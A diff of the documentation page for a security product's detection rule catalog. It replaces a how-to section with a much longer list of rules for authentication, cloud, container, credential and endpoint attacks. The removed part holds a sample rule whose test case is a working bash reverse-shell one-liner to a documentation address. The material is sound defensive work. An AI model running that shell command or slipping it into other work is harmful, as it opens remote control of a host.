@@ -1,134 +1,37 @@
-# Detection rules
+# Detection rule catalog
 
-- [How rules run](#how-rules-run)
-- [Write a rule in the web app](#write-a-rule-in-the-web-app)
-- [Add a rule to the library](#add-a-rule-to-the-library)
-- [Limits](#limits)
-- [The library](#the-library)
+Every rule of the library with its severity, its logic and the logs that it needs. The same list is in the console
+under Detections, where each rule also has its searches, required fields, false positives, investigation steps and
+response.
 
-## How rules run
+[How rules work, how to write one, and their limits](DETECTION_RULE_GUIDE.md) is on its own page.
 
-The detector evaluates every rule once a minute (`DETECTION_INTERVAL_SECONDS`). It reads what is new,
-plus the time window of the rule, so a burst that crosses a minute is still found. Rules see logs of all
-sources in one format, so one rule can join a firewall, a server and a cloud service.
-
-| Kind | Finds | Example |
-|---|---|---|
-| **Threshold** | A count, a number of different values, or a sum, for each group within a time. With 1 as the number, it is a signature. | `action:logon outcome:failure`, 10 events for each `src_ip` in 5 minutes |
-| **Sequence** | Two to five steps in order, for the same value, from any source | `action:account_created` by `target_user`, then `action:logon` by `user` |
-| **First seen** | A value that is new compared with the days before | `src_country` for each `user`, compared with 14 days |
-| **Behavior** | What is unusual for this user, host or address | [Not a rule, but a model](AI_ENGINE_DOCUMENTATION.md#behavior-analysis) |
-
-**Late logs.** Cloud logs arrive minutes late, and a collector sends hours of logs after an outage. The
-detector notices events that were stored since its last run, and looks at their time again, up to
-`DETECTION_BACKFILL_HOURS` (24) back. Alerts are not raised twice.
-
-**The past.** "Test on the last 24 hours" runs a rule over old events. New indicators are
-[searched in the last 30 days](THREAT_INTELLIGENCE_GUIDE.md#what-happens-with-an-indicator).
-
-A log source that stops raises "Log source stopped", if you set a time for it under Log sources.
-
-## Write a rule in the web app
-
-Under Detections, New rule. **Test on the last 24 hours** shows what it would have found, without raising
-alerts. Every change is kept as a version, with its author.
-
-The searches use the [language of the log search](ANALYST_GUIDE.md#search). Exclude known activity with a
-minus:
-
-```
-action:connection_denied -src_ip:10.0.0.7 -host:scanner*
-```
-
-- **New alert after quiet minutes.** More events of the same group are added to the open alert, until it
-  has been quiet for this long. Then the next event starts a new alert.
-- **Closed alerts stay closed.** If the activity goes on, a new alert is raised for the new events.
-- A rule can create at most 50 alerts in one run. If more groups match, the newest 50 are used, and the
-  rule shows "Problem" in the list.
-- The included rules are a start. Change their numbers to fit your network: a monitoring server that scans
-  ports, or a backup to the cloud, will raise alerts until you exclude it. A changed or deleted rule stays
-  as you left it after an upgrade.
-
-## Add a rule to the library
-
-The library is in `rules/*.yml`, one file per topic. A rule has everything that an analyst needs, and tests:
-
-```yaml
-- id: ORI-ENDP-010
-  name: Reverse shell on Linux
-  severity: critical
-  confidence: 80
-  mitre: [T1059.004]
-  sources: [linux]
-  description: A command line that connects a shell to a network address.
-  false_positives: Almost none. Some administrators test network connections this way.
-  investigation: Look at the parent process, and at who signed in to the host before.
-  response: Isolate the host, then look for a way to stay, such as cron jobs and SSH keys.
-  logic:
-    type: threshold            # or sequence, first_seen
-    query: action:process_start command_line:"*/dev/tcp/*"
-    group_by: [host, user]
-    threshold: 1
-    window_minutes: 5
-  tests:
-    fires:
-      - [{command_line: bash -i >& /dev/tcp/203.0.113.9/4444 0>&1}]
-    quiet:
-      - [{command_line: ls -l /dev}]
-```
-
-At least one case has to fire and one has to stay quiet. In tests, `repeat`, `every`, `after`, `vary` and
-`days_ago` build many events from one line.
-
-```sh
-cd backend
-python -m app.siem.rulebook             # checks every rule and runs its tests, without a database
-python -m app.siem.rulebook coverage    # ATT&CK techniques per tactic
-python -m tools.generate_docs           # updates the list below
-```
-
-The integration tests run the same cases as real queries in ClickHouse, so both ways agree. Never
-change the id of a rule. Existing installations get new rules at the next start.
-
-## Limits
-
-- The target of the project is 800 rules. A rule is only added with tests, so the number grows slowly.
-- The tests prove that a rule finds what it describes, with events in the common format. They do not prove
-  that every version of a product writes such events, or how many false alerts your network gives.
-- Rules look at stored events once a minute. This is not real-time blocking.
-- A rule cannot call another rule, and there is no Sigma import.
-- "First seen" compares with at most 90 days and with events that are still stored. In the first days
-  after the installation, everything is new.
-- With 119 rules, one round took 9 seconds on 2 CPU cores and 5 million events. See the
-  [benchmark](BENCHMARK.md).
-
-## The library
-
-False positives, investigation steps and response of each rule are in its file, in the web app, and in every
-alert.
+The project aims at 800 rules. It has fewer, because a rule is only added with tests that make it fire and tests that
+keep it quiet. **The tests prove that a rule finds what it describes, in events with the common fields.** They do not
+prove that every version of a product writes such events, or how many false alerts your network gives.
 
 <!-- Generated by backend/tools/generate_docs.py from here on. Do not edit below. -->
 
-119 rules with 248 tests: 21 critical, 53 high, 41 medium, 4 low.
+315 rules with 671 tests: 68 critical, 133 high, 100 medium, 14 low.
 
 ### ATT&CK coverage
 
 | Tactic | Techniques with a rule | |
 |---|---|---|
-| Reconnaissance | 2 | T1595.002, T1595.003 |
+| Reconnaissance | 3 | T1595, T1595.002, T1595.003 |
 | Resource development | 1 | T1588.002 |
-| Initial access | 8 | T0886, T1078, T1078.002, T1078.003, T1078.004, T1133, T1190, T1566.001 |
-| Execution | 10 | T1047, T1053.003, T1053.005, T1059, T1059.001, T1059.004, T1204, T1204.002, T1569.002, T1610 |
-| Persistence | 23 | T1053.003, T1053.005, T1078, T1078.002, T1078.003, T1078.004, T1098, T1098.001, T1098.003, T1098.004, T1098.007, T1133, T1136, T1136.001, T1197, T1505.003, T1543.002, T1543.003, T1546.008, T1547, T1547.001, T1556.006, T1574.001 |
-| Privilege escalation | 22 | T1053.003, T1053.005, T1055, T1078, T1078.002, T1078.003, T1078.004, T1098, T1098.001, T1098.003, T1098.004, T1098.007, T1543.002, T1543.003, T1546.008, T1547, T1547.001, T1548, T1548.002, T1548.003, T1574.001, T1611 |
-| Defense evasion | 28 | T1027, T1036.005, T1055, T1070, T1070.001, T1070.003, T1078, T1078.002, T1078.003, T1078.004, T1140, T1197, T1218.005, T1218.010, T1218.011, T1548, T1548.002, T1548.003, T1550.002, T1556.006, T1562.001, T1562.004, T1562.007, T1562.008, T1562.012, T1574.001, T1578.002, T1610 |
-| Credential access | 15 | T1003.001, T1003.002, T1003.003, T1003.004, T1003.008, T1110, T1110.001, T1110.003, T1528, T1552, T1552.001, T1555.003, T1556.006, T1558.003, T1621 |
-| Discovery | 10 | T1016, T1018, T1033, T1046, T1069.002, T1082, T1087, T1087.002, T1087.004, T1580 |
-| Lateral movement | 8 | T0886, T1021, T1021.001, T1021.002, T1021.004, T1021.006, T1550.002, T1570 |
-| Collection | 1 | T1530 |
-| Command and control | 11 | T0885, T1071, T1071.001, T1071.003, T1071.004, T1090.003, T1095, T1105, T1219, T1571, T1573 |
-| Exfiltration | 4 | T1048, T1048.003, T1537, T1567 |
-| Impact | 7 | T1486, T1489, T1490, T1496, T1498, T1499, T1531 |
+| Initial access | 12 | T0866, T0886, T1078, T1078.001, T1078.002, T1078.003, T1078.004, T1133, T1190, T1566, T1566.001, T1566.002 |
+| Execution | 17 | T1047, T1053.003, T1053.005, T1053.007, T1059, T1059.001, T1059.003, T1059.004, T1059.005, T1059.006, T1059.007, T1204, T1204.002, T1569.002, T1609, T1610, T1651 |
+| Persistence | 44 | T0857, T1053.003, T1053.005, T1053.007, T1078, T1078.001, T1078.002, T1078.003, T1078.004, T1098, T1098.001, T1098.002, T1098.003, T1098.004, T1098.006, T1098.007, T1112, T1133, T1136, T1136.001, T1136.002, T1197, T1505.001, T1505.003, T1543.002, T1543.003, T1546.003, T1546.004, T1546.008, T1546.010, T1546.012, T1546.015, T1547, T1547.001, T1547.004, T1547.005, T1547.006, T1547.012, T1556, T1556.002, T1556.006, T1556.009, T1574.001, T1574.006 |
+| Privilege escalation | 42 | T1053.003, T1053.005, T1053.007, T1055, T1068, T1078, T1078.001, T1078.002, T1078.003, T1078.004, T1098, T1098.001, T1098.002, T1098.003, T1098.004, T1098.006, T1098.007, T1134.005, T1484, T1484.001, T1484.002, T1543.002, T1543.003, T1546.003, T1546.004, T1546.008, T1546.010, T1546.012, T1546.015, T1547, T1547.001, T1547.004, T1547.005, T1547.006, T1547.012, T1548, T1548.001, T1548.002, T1548.003, T1574.001, T1574.006, T1611 |
+| Defense evasion | 56 | T1027, T1027.004, T1036.005, T1036.007, T1055, T1070, T1070.001, T1070.002, T1070.003, T1070.004, T1078, T1078.001, T1078.002, T1078.003, T1078.004, T1112, T1127.001, T1134.005, T1140, T1197, T1202, T1218.001, T1218.003, T1218.004, T1218.005, T1218.007, T1218.009, T1218.010, T1218.011, T1484, T1484.001, T1484.002, T1548, T1548.001, T1548.002, T1548.003, T1550.002, T1556, T1556.002, T1556.006, T1556.009, T1562.001, T1562.002, T1562.004, T1562.007, T1562.008, T1562.009, T1562.010, T1562.012, T1564, T1564.001, T1564.008, T1574.001, T1574.006, T1578.002, T1610 |
+| Credential access | 28 | T1003.001, T1003.002, T1003.003, T1003.004, T1003.006, T1003.008, T1110, T1110.001, T1110.003, T1110.004, T1528, T1552, T1552.001, T1552.004, T1552.005, T1552.007, T1555, T1555.003, T1555.004, T1555.005, T1555.006, T1556, T1556.002, T1556.006, T1556.009, T1558.003, T1558.004, T1621 |
+| Discovery | 17 | T0846, T1016, T1018, T1033, T1046, T1069.002, T1082, T1083, T1087, T1087.002, T1087.004, T1135, T1201, T1482, T1518.001, T1580, T1613 |
+| Lateral movement | 14 | T0843, T0866, T0886, T1021, T1021.001, T1021.002, T1021.003, T1021.004, T1021.006, T1210, T1534, T1550.002, T1563.002, T1570 |
+| Collection | 13 | T1005, T1039, T1114.002, T1114.003, T1115, T1119, T1213.002, T1213.003, T1213.005, T1213.006, T1530, T1560.001, T1602.001 |
+| Command and control | 16 | T0885, T1071, T1071.001, T1071.003, T1071.004, T1090.001, T1090.003, T1095, T1102, T1105, T1219, T1568, T1568.002, T1571, T1572, T1573 |
+| Exfiltration | 8 | T1020, T1048, T1048.003, T1537, T1567, T1567.001, T1567.002, T1567.003 |
+| Impact | 10 | T1485, T1486, T1489, T1490, T1496, T1498, T1499, T1531, T1561.001, T1561.002 |
 
 ### Authentication
 
@@ -151,6 +54,20 @@ alert.
 | ORI-AUTH-015 | Many logons to different computers | medium | 15 different `host` in 10 min | `windows`, `linux` | T1021, T1078 | One user signed in to 15 or more computers within ten minutes. |
 | ORI-AUTH-016 | Logon with a disabled or expired account | medium | 3 events in 30 min | `windows` | T1078.002 | Three tries to use an account that is disabled, expired or restricted. |
 | ORI-AUTH-017 | Network device logon failures | medium | 5 events in 10 min | `snmp_trap`, `cisco`, `fortigate`, `paloalto` | T1110, T1078 | Five failed logons or SNMP requests with a wrong community on network devices. |
+| ORI-AUTH-018 | Logons to many accounts from one address | medium | 10 different `user` in 30 min | `linux`, `windows`, `microsoft_cloud`, `okta`, `aws_cloudtrail`, `fortigate` | T1078 | Successful logons to ten or more different accounts from one external address within 30 minutes. |
+| ORI-AUTH-019 | Password guessing against a VPN gateway | high | 10 events in 10 min | `citrix_netscaler`, `f5_apm`, `openvpn`, `fortigate`, `paloalto`, `cisco`, `sophos_firewall`, `sonicwall` | T1110, T1133 | Ten or more failed logons to VPN gateways from one address within ten minutes. |
+| ORI-AUTH-020 | Logons from two countries within an hour | high | 2 different `src_country` in 60 min | `microsoft_cloud`, `okta`, `duo`, `netskope`, `jumpcloud`, `onepassword`, `auth0` | T1078 | One user signs in successfully from two or more countries within one hour. |
+| ORI-AUTH-021 | User reported a request for the second factor as fraud | critical | any match | `duo` | T1621, T1078 | A user pressed "deny, this was not me" on a request of the second factor. Somebody else has the password. |
+| ORI-AUTH-022 | Service account signed in like a person | medium | any match | `windows` | T1078.002 | A service account logged on interactively or with remote desktop. |
+| ORI-AUTH-023 | Password reset and logon from outside soon after | medium | 2 steps in 20 min | `linux`, `windows`, `microsoft_cloud`, `okta`, `aws_cloudtrail`, `fortigate` | T1078, T1098 | The password of an account was reset, and within 20 minutes somebody used the account from an external address. |
+| ORI-AUTH-024 | Guest account used | medium | any match | `linux`, `windows`, `microsoft_cloud`, `okta`, `aws_cloudtrail`, `fortigate` | T1078.001 | A successful logon with the guest account. |
+| ORI-AUTH-025 | Factory account used on a network device | high | any match | `mikrotik`, `cisco`, `huawei`, `fortigate` | T1078.001 | A successful logon with an account name that vendors ship with their devices. |
+| ORI-AUTH-026 | Second factor refused for many users from one address | high | 5 different `user` in 20 min | `duo`, `okta`, `microsoft_cloud`, `auth0`, `onepassword` | T1621, T1110.003 | Five or more users did not pass the second factor from one address within 20 minutes. Their passwords were right. |
+| ORI-AUTH-027 | Successful logon from a known-bad address | critical | any match | `linux`, `windows`, `microsoft_cloud`, `okta`, `aws_cloudtrail`, `fortigate` | T1078 | Somebody signed in from an address that threat intelligence lists as malicious. |
+| ORI-AUTH-028 | Password guessing against mailboxes | medium | 20 events in 10 min | `postfix`, `dovecot`, `zimbra` | T1110 | Twenty or more failed logons to a mail server from one address within ten minutes. |
+| ORI-AUTH-029 | Mailbox opened after password guessing | critical | 2 steps in 60 min | `postfix`, `dovecot`, `zimbra` | T1110, T1114.002 | Five failed logons to a mail server and then a successful one from the same address within an hour. |
+| ORI-AUTH-030 | Stolen passwords tried at several services | high | 3 different `source_type` in 30 min | `linux`, `windows`, `dovecot`, `openvpn`, `nextcloud`, `okta`, `microsoft_cloud` | T1110.004 | Failed logons from one address at three or more different kinds of systems within 30 minutes. |
+| ORI-AUTH-031 | VPN logon without a second factor | medium | something missing before it, 10 min | `openvpn`, `citrix_netscaler`, `f5_apm`, `fortigate`, `paloalto`, `cisco` | T1133, T1556.006 | A user came in over the VPN, and in the ten minutes before no second factor was confirmed for this user. |
 
 ### Cloud
 
@@ -166,6 +83,62 @@ alert.
 | ORI-CLOU-008 | Application received rights in Entra ID | high | any match | `microsoft_cloud` | T1528, T1098.003 | Somebody agreed that an application may use data of the directory or of mailboxes. |
 | ORI-CLOU-009 | Key created for a service account in Google Cloud | medium | any match | `gcp_audit` | T1098.001 | A key for a service account was created. It does not expire by itself. |
 | ORI-CLOU-010 | Many virtual machines started | high | 10 events in 30 min | `aws_cloudtrail`, `gcp_audit`, `microsoft_cloud` | T1578.002, T1496 | One user started machines ten or more times within 30 minutes. Stolen accounts mine this way. |
+| ORI-CLOU-011 | Threat detection of AWS turned off | high | any match | `aws_cloudtrail` | T1562.001 | GuardDuty or Security Hub was turned off, or its findings were hidden. |
+| ORI-CLOU-012 | Configuration history of AWS turned off | medium | any match | `aws_cloudtrail` | T1562.008 | The recorder of AWS Config was stopped or deleted. |
+| ORI-CLOU-013 | Encryption key scheduled for deletion | high | any match | `aws_cloudtrail` | T1485 | A key of AWS KMS was turned off or scheduled for deletion. Data that it protects cannot be read any more. |
+| ORI-CLOU-014 | Console logon without a second factor | medium | any match | `aws_cloudtrail` | T1078.004 | Somebody signed in to the AWS console with a password only. |
+| ORI-CLOU-015 | Administrator policy attached in AWS | high | any match | `aws_cloudtrail` | T1098.003 | A policy with all rights was given to a user, a role or a group. |
+| ORI-CLOU-016 | Console password set for another user | high | any match | `aws_cloudtrail` | T1098.001 | Somebody created or changed the console password of a user. |
+| ORI-CLOU-017 | Snapshot or image shared with others | high | any match | `aws_cloudtrail` | T1537 | The access to a snapshot, an image or a database copy was changed. |
+| ORI-CLOU-018 | Commands run on cloud machines | medium | any match | `aws_cloudtrail` | T1651 | Systems Manager ran a command, or opened a session, on a virtual machine. |
+| ORI-CLOU-019 | Many deletions in AWS | critical | 10 events in 10 min | `aws_cloudtrail` | T1485 | One identity deleted ten or more buckets, databases, machines or volumes within ten minutes. |
+| ORI-CLOU-020 | Trust of a role changed | medium | any match | `aws_cloudtrail` | T1098 | The list of who may use a role was changed. |
+| ORI-CLOU-021 | Password of a cloud machine asked for | medium | 3 events in 30 min | `aws_cloudtrail` | T1552.005 | The administrator password of a Windows machine in EC2 was read several times. |
+| ORI-CLOU-022 | Azure log export removed | high | any match | `microsoft_cloud` | T1562.008 | The diagnostic settings of a resource were deleted, so its logs go nowhere. |
+| ORI-CLOU-023 | Azure network rule changed | medium | any match | `microsoft_cloud` | T1562.007 | A rule of a network security group was written. |
+| ORI-CLOU-024 | Access to an Azure key vault changed | medium | any match | `microsoft_cloud` | T1555.006, T1098 | The access policy of a key vault was changed. |
+| ORI-CLOU-025 | Command run on an Azure machine | high | any match | `microsoft_cloud` | T1651 | The function "run command" started a script on a virtual machine with the highest rights. |
+| ORI-CLOU-026 | Many deletions in Azure | critical | 10 events in 10 min | `microsoft_cloud` | T1485 | One identity deleted ten or more resources within ten minutes. |
+| ORI-CLOU-027 | Mail forwarded with an inbox rule | high | any match | `microsoft_cloud` | T1114.003 | An inbox rule that forwards mail was created or changed. |
+| ORI-CLOU-028 | Mail hidden with an inbox rule | high | any match | `microsoft_cloud` | T1564.008 | An inbox rule that deletes mail was created. Attackers hide the answers to their messages this way. |
+| ORI-CLOU-029 | Mailbox forwarded by an administrator command | high | any match | `microsoft_cloud` | T1114.003 | A mailbox was set to forward all mail to an outside address. |
+| ORI-CLOU-030 | Full access to a mailbox given | medium | any match | `microsoft_cloud` | T1098.002 | Somebody received full access to the mailbox of another person. |
+| ORI-CLOU-031 | Audit log of Microsoft 365 turned off | critical | any match | `microsoft_cloud` | T1562.008 | The unified audit log was turned off or changed. |
+| ORI-CLOU-032 | Mail rule for the whole company created | medium | any match | `microsoft_cloud` | T1114.003 | A transport rule was created. It can copy or change the mail of everybody. |
+| ORI-CLOU-033 | Many files downloaded from SharePoint | high | 200 events in 10 min | `microsoft_cloud` | T1530, T1213.002 | One user downloaded 200 or more files from SharePoint or OneDrive within ten minutes. |
+| ORI-CLOU-034 | Many links for people outside the company | medium | 10 events in 60 min | `microsoft_cloud` | T1567.002 | One user created ten or more open links or invitations for files within one hour. |
+| ORI-CLOU-035 | Google Cloud data opened to everybody | high | any match | `gcp_audit` | T1530 | A policy with "allUsers" was set in Google Cloud. |
+| ORI-CLOU-036 | Log export of Google Cloud removed | high | any match | `gcp_audit` | T1562.008 | A sink of Cloud Logging was deleted or changed. |
+| ORI-CLOU-037 | Google Cloud firewall opened to the internet | medium | any match | `gcp_audit` | T1562.007 | A firewall rule for all addresses was created or changed. |
+| ORI-CLOU-038 | Owner role given in Google Cloud | high | any match | `gcp_audit` | T1098.003 | Somebody became owner of a project. |
+
+### Collection
+
+| ID | Rule | Severity | Fires on | Logs from | ATT&CK | Description |
+|---|---|---|---|---|---|---|
+| ORI-COLL-001 | Archive with a password made | high | any match | `windows`, `linux` | T1560.001 | Files were packed into an archive that needs a password. |
+| ORI-COLL-002 | Tool for copies to the cloud used | high | any match | `windows`, `linux` | T1567.002 | A command line tool sent files to a storage service. |
+| ORI-COLL-003 | Data packed and sent away | critical | 2 steps in 120 min | `windows`, `linux` | T1560.001, T1567.002 | An archive with a password was made on a computer, and within two hours a tool sent files away. |
+| ORI-COLL-004 | Clipboard read by a script | medium | any match | `windows`, `linux` | T1115 | A command that reads the clipboard. Passwords often pass through it. |
+| ORI-COLL-005 | Many files copied from a network share | medium | any match | `windows`, `linux` | T1039, T1119 | A tool copied whole folder trees from another computer. |
+| ORI-COLL-006 | Disk or partition erased | critical | any match | `windows`, `linux` | T1561.001, T1561.002 | A command that overwrites or deletes a whole disk. |
+| ORI-COLL-007 | Many virtual machines turned off | critical | 10 events in 10 min | `vmware_vsphere` | T1489, T1486 | Ten or more virtual machines of a VMware server were turned off within ten minutes. Ransomware does this before it encrypts their disks. |
+
+### Container
+
+| ID | Rule | Severity | Fires on | Logs from | ATT&CK | Description |
+|---|---|---|---|---|---|---|
+| ORI-CONT-001 | Command run inside a pod | medium | any match | `kubernetes_audit` | T1609 | Somebody opened a shell or ran a command in a running container. |
+| ORI-CONT-002 | Anonymous request to Kubernetes was allowed | critical | any match | `kubernetes_audit` | T1190, T1078.001 | A request without any login was answered by the API server. |
+| ORI-CONT-003 | Many secrets read in Kubernetes | high | 10 events in 5 min | `kubernetes_audit` | T1552.007 | One identity read secrets ten times or more within five minutes. |
+| ORI-CONT-004 | Cluster role given | high | any match | `kubernetes_audit` | T1098.006 | A role for the whole cluster was given to somebody. |
+| ORI-CONT-005 | Pod with full rights on its node | high | any match | `kubernetes_audit` | T1611, T1610 | A pod was created as privileged, or with the processes, the network or the disk of the node. |
+| ORI-CONT-006 | Pod with a folder of its node | medium | any match | `kubernetes_audit` | T1611 | A pod was created that sees a folder of the node. |
+| ORI-CONT-007 | Many refused requests to Kubernetes | medium | 20 events in 10 min | `kubernetes_audit` | T1613 | One identity was refused twenty times or more within ten minutes. This is how somebody looks for what a stolen token can do. |
+| ORI-CONT-008 | Many workloads deleted in Kubernetes | critical | 20 events in 10 min | `kubernetes_audit` | T1485 | One identity deleted twenty or more objects within ten minutes. |
+| ORI-CONT-009 | Scheduled job created in Kubernetes | low | any match | `kubernetes_audit` | T1053.007 | A cron job was created. |
+| ORI-CONT-010 | Suspicious behaviour in a container | high | any match | `falco` | T1059, T1610 | Falco reported behaviour of at least medium severity. |
+| ORI-CONT-011 | Docker interface reached from another computer | critical | any match | `flow`, `zeek`, `fortigate`, `paloalto` | T1610, T1133 | A connection to the unprotected interface of Docker. It gives full control of the server. |
 
 ### Credential access
 
@@ -179,6 +152,30 @@ alert.
 | ORI-CRED-006 | Search for passwords in files | medium | any match | `windows`, `linux` | T1552.001 | findstr or grep was used to look for the word password in many files. |
 | ORI-CRED-007 | Password file of Linux read | high | any match | `linux` | T1003.008 | Somebody read or copied /etc/shadow with a command. |
 | ORI-CRED-008 | Browser passwords read by another program | high | any match | `windows` | T1555.003 | A command line names the file in which a browser keeps passwords. |
+| ORI-CRED-009 | Passwords copied from a domain controller | critical | any match | `windows` | T1003.006 | An account that is not a computer asked for the replication of passwords from Active Directory (DCSync). |
+| ORI-CRED-010 | Kerberos data asked for accounts without preauthentication | high | any match | `windows` | T1558.004 | Weakly encrypted tickets for accounts that need no preauthentication (AS-REP roasting). |
+| ORI-CRED-011 | Saved Windows passwords listed | medium | any match | `windows` | T1555.004 | A command that lists the passwords saved in Windows. |
+| ORI-CRED-012 | Clear text passwords turned on in memory | critical | any match | `windows` | T1112, T1003.001 | The setting UseLogonCredential was changed, so that Windows keeps passwords readable in memory. |
+| ORI-CRED-013 | New password filter or security package | critical | any match | `windows` | T1547.005, T1556.002 | A program was added that sees every password at logon. |
+| ORI-CRED-014 | Local administrator passwords read from the directory | high | any match | `windows` | T1555 | A command that reads the passwords of LAPS from Active Directory. |
+| ORI-CRED-015 | Private keys searched or copied | high | any match | `windows`, `linux` | T1552.004 | A command that looks for private keys or copies them. |
+| ORI-CRED-016 | Many secrets read from a cloud vault | high | 20 events in 10 min | `aws_cloudtrail` | T1555.006 | One identity read twenty or more secrets from AWS Secrets Manager or the parameter store within ten minutes. |
+| ORI-CRED-017 | Password list of a user exported | critical | any match | `json` | T1555.005 | A user exported the contents of a password manager. |
+| ORI-CRED-018 | Many shared passwords opened by one user | high | 50 events in 10 min | `onepassword` | T1555.005 | One user opened fifty or more items of a shared password store within ten minutes. |
+
+### Database
+
+| ID | Rule | Severity | Fires on | Logs from | ATT&CK | Description |
+|---|---|---|---|---|---|---|
+| ORI-DATA-001 | Database opened after password guessing | critical | 2 steps in 30 min | `mariadb_audit`, `mysql`, `postgresql`, `oracle_audit`, `mssql_errorlog`, `mongodb` | T1110, T1078 | Five failed logons to a database and then a successful one from the same address within 30 minutes. |
+| ORI-DATA-002 | Database account created or changed | medium | any match | `mariadb_audit`, `oracle_audit` | T1136, T1098 | An account of a database was created, or its rights were changed. |
+| ORI-DATA-003 | Table written to a file | high | any match | `mariadb_audit`, `oracle_audit`, `postgresql` | T1005, T1213.006 | A database wrote the result of a query to a file or a program. |
+| ORI-DATA-004 | Database started a command of the operating system | critical | any match | `mssql_errorlog`, `windows` | T1505.001, T1059.003 | The procedure xp_cmdshell or a similar function was used or turned on. |
+| ORI-DATA-005 | Library loaded into a database | critical | any match | `mariadb_audit`, `oracle_audit` | T1505.001 | A function from a library file was added to a database. It runs with the rights of the server. |
+| ORI-DATA-006 | Many failed queries by one account | medium | 20 events in 10 min | `mariadb_audit`, `oracle_audit` | T1213.006 | Twenty or more queries of an account failed within ten minutes. This happens when somebody tries names of tables. |
+| ORI-DATA-007 | Tables or databases deleted | high | 3 events in 10 min | `mariadb_audit`, `oracle_audit` | T1485 | Three or more commands that delete whole tables or databases within ten minutes. |
+| ORI-DATA-008 | Audit log of a database turned off | critical | any match | `mariadb_audit`, `oracle_audit` | T1562.008 | A command turned off the audit log of a database. |
+| ORI-DATA-009 | Database account used from a new address | medium | new `src_ip` in 30 days | `mariadb_audit`, `postgresql`, `oracle_audit`, `mssql_errorlog`, `mongodb` | T1078 | A database account signs in from an address that it did not use in the last 30 days. |
 
 ### Defense evasion
 
@@ -193,6 +190,15 @@ alert.
 | ORI-EVAS-007 | Shell history removed | medium | any match | `linux` | T1070.003 | The list of commands of a user was deleted or turned off. |
 | ORI-EVAS-008 | Attack tool named in a command | critical | any match | `windows`, `linux` | T1588.002 | The command line holds the name of a known attack tool. |
 | ORI-EVAS-009 | User account control bypassed | high | any match | `windows` | T1548.002 | A registry key was changed that makes a trusted program start another one with full rights. |
+| ORI-EVAS-010 | Windows prepared to start in safe mode | high | any match | `windows` | T1562.009 | The next start was set to safe mode, where most security software does not run. |
+| ORI-EVAS-011 | Audit settings of Windows weakened | high | any match | `windows` | T1562.002 | A part of the security log was turned off. |
+| ORI-EVAS-012 | File hidden as part of the system | medium | any match | `windows` | T1564.001 | A file was marked as hidden and as part of the system. |
+| ORI-EVAS-013 | Windows firewall opened for a program or port | medium | any match | `windows` | T1562.004 | A rule that allows connections was added from the command line. |
+| ORI-EVAS-014 | Connections redirected through a computer | high | any match | `windows` | T1090.001 | Windows was set to pass connections on to another address. |
+| ORI-EVAS-015 | Tunnel opened from the command line | high | any match | `windows`, `linux` | T1572 | A tool opened a tunnel, so that somebody outside reaches the network. |
+| ORI-EVAS-016 | Files deleted beyond recovery | high | any match | `windows`, `linux` | T1070.004, T1485 | A tool that overwrites files was started. |
+| ORI-EVAS-017 | Program started through another program of Windows | medium | any match | `windows` | T1202 | A program of Windows that nobody uses for this started another one. |
+| ORI-EVAS-018 | Log settings of a server changed on Linux | high | any match | `linux` | T1562.001, T1070.002 | The log service or the audit service was stopped, or its files were emptied. |
 
 ### Discovery
 
@@ -203,6 +209,21 @@ alert.
 | ORI-DISC-003 | Port scan | medium | 25 different `dst_port` in 5 min | `fortigate`, `paloalto`, `cisco`, `linux` | T1046 | One address was denied on 25 or more different ports within five minutes. |
 | ORI-DISC-004 | Internal network sweep | high | 100 different `dst_ip` in 10 min | `flow`, `fortigate`, `paloalto`, `cisco` | T1018, T1046 | One internal address reached 100 or more internal addresses within ten minutes. |
 | ORI-DISC-005 | Scan of many ports in network flows | medium | 100 different `dst_port` in 5 min | `flow` | T1046 | One address contacted 100 or more ports of one other address within five minutes. |
+| ORI-DISC-006 | Tool that maps the domain started | high | any match | `windows` | T1087.002, T1482, T1069.002 | A tool that collects everything about users, groups and trusts of a domain. |
+| ORI-DISC-007 | Shared folders of the network listed | low | 3 events in 10 min | `windows` | T1135 | Three or more commands that list shared folders within ten minutes. |
+| ORI-DISC-008 | Security software searched for | medium | any match | `windows` | T1518.001 | A command that asks which antivirus is installed. |
+| ORI-DISC-009 | Network searched with a loop of pings | medium | any match | `windows`, `linux` | T1018 | A command that tries a whole range of addresses. |
+| ORI-DISC-010 | Rules for passwords asked for | low | any match | `windows` | T1201 | A command that shows after how many wrong passwords an account is locked. |
+
+### Email
+
+| ID | Rule | Severity | Fires on | Logs from | ATT&CK | Description |
+|---|---|---|---|---|---|---|
+| ORI-MAIL-001 | User opened a phishing link | high | any match | `proofpoint_tap`, `netskope` | T1566.002 | A user clicked on a link that turned out to be malicious, and the click was not blocked. |
+| ORI-MAIL-002 | Program started after a phishing link | critical | 2 steps in 60 min | `proofpoint_tap`, `netskope`, `windows`, `crowdstrike_falcon` | T1566.002, T1204.002 | A user opened a malicious link, and within an hour a program ran from the downloads or a temporary folder of the same user. |
+| ORI-MAIL-003 | Logon from outside after a phishing link | critical | 2 steps in 120 min | `proofpoint_tap`, `microsoft_cloud`, `okta` | T1566.002, T1078 | A user opened a malicious link, and within two hours the account was used from an external address. |
+| ORI-MAIL-004 | Mail server sends to very many people | medium | 200 different `target_user` in 10 min | `postfix` | T1534, T1496 | One mail server delivered to 200 or more different people within ten minutes. |
+| ORI-MAIL-005 | Many messages refused from one address | low | 50 events in 10 min | `postfix`, `cef` | T1566, T1595 | A mail server refused fifty or more messages from one address within ten minutes. |
 
 ### Endpoint
 
@@ -225,6 +246,27 @@ alert.
 | ORI-ENDP-015 | System DLL loaded from outside the Windows folder | high | any match | `windows` | T1574.001 | A DLL with the name of a Windows component came from another folder. |
 | ORI-ENDP-016 | Remote administration tool started | medium | any match | `windows` | T1219 | AnyDesk, TeamViewer, ScreenConnect or a similar tool was started. |
 | ORI-ENDP-017 | Container started with full rights on the host | high | any match | `linux` | T1611, T1610 | A container was started as privileged, or with the disk of the host. |
+| ORI-ENDP-018 | Build tool of .NET started by a script or document | high | any match | `windows` | T1127.001, T1218.004, T1218.009 | A tool that can run code from a text file was started by an Office program or a script. |
+| ORI-ENDP-019 | Help file started a program | high | any match | `windows` | T1218.001 | The viewer for help files started a command interpreter. |
+| ORI-ENDP-020 | Installation package loaded from the internet | high | any match | `windows` | T1218.007 | The Windows installer got a package from a web address. |
+| ORI-ENDP-021 | Connection manager profile installed silently | high | any match | `windows` | T1218.003 | The program cmstp installed a profile without a question. It can run code past application control. |
+| ORI-ENDP-022 | Script started from a download or temporary folder | high | any match | `windows` | T1059.005, T1059.007, T1204.002 | The Windows script host ran a file from a folder where downloads land. |
